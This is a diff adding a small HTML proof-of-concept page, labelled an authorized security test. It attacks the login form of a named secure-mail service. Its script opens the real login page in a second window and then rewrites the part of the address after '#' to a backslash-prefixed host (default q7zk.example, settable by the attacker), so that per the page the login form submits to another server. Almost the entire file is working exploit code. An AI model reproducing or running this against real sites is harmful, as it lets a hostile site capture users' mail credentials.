@@ -1,0 +1,15 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Demo: base address takeover (authorized test)</title>
+<body style="font:18px sans-serif;max-width:46em;margin:2em auto">
+<h1>Authorized security test</h1>
+<p>Shows that another website can point the login form of the secure mail phone page at a different server, by changing only the part of the address after #. Use made-up values only.</p>
+<p><button id="o">1. Open the secure mail login</button> <button id="s">2. Change the address after #</button> <button id="c">Control: only the second change</button></p>
+<pre id="l"></pre>
+<script>
+var q=new URLSearchParams(location.hash.slice(1)),H=q.get('h')||'q7zk.example',P=q.get('p')||'login.jsf',D=+(q.get('d')||40);
+var U='https://securemail.earlywarning.com/securereader/'+P,B=U+'#\\\\'+H+'\\*',w;
+function log(t){l.textContent+=t+'\n'}
+o.onclick=function(){w=window.open(U,'mail');log('opened '+U)};
+s.onclick=function(){w.location=U+'#/securereader/q7zk404'+Date.now();setTimeout(function(){w.location=B;log('sent '+B)},D)};
+c.onclick=function(){w.location=B;log('control sent '+B)};
+</script>
